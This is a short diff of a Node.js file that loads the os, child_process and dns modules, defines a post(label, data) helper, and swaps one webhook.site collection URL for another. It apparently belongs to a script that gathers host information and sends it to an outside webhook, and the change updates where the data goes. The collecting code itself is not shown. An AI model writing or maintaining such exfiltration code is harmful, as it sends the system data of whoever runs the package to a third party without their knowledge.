@@ -6,7 +6,7 @@ var os = require("os");
 var child_process = require("child_process");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/5e763965-f590-4c33-9de6-d3d509c0fe95";
+var WEBHOOK = "https://webhook.site/f9602b21-1811-4585-ba71-43e80be04550";
 
 function post(label, data) {
   return new Promise(function (resolve) {
